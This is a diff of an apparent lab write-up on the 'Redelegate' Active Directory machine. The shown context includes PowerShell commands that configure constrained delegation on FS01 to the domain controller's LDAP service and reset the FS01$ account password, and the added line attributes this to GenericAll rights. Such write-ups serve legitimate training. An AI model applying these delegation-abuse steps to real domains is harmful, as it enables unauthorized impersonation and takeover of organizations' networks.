@@ -2,7 +2,7 @@
 publish: true
 title: Redelegate
 created: 2026-12-28T23:02:25.211Z
-modified: 2026-12-31T01:15:40.861Z
+modified: 2026-12-31T01:16:22.371Z
 ---
 
 Initial Nmap Scan:
@@ -209,7 +209,7 @@ After that, we can specify that the above account can impersonate anyone, specif
 Set-ADObject -Identity "CN=FS01,CN=COMPUTERS,DC=REDELEGATE,DC=VL" -Add @{"msDS-AllowedToDelegateTo"="ldap/dc.redelegate.vl"}
 ```
 
-We also need to be able to control the FS01$ account to pull this impersonation off, so we set a password for it that we can use.
+We also need to be able to control the FS01$ account to pull this impersonation off, so we set a password for it that we can use We're able to do this because of the GenericAll permissions our compromised user has.
 ```
 Set-ADAccountPassword -Identity "FS01$" -Reset -NewPassword (ConvertTo-SecureString 'Password123!' -AsPlainText -Force)
 ```
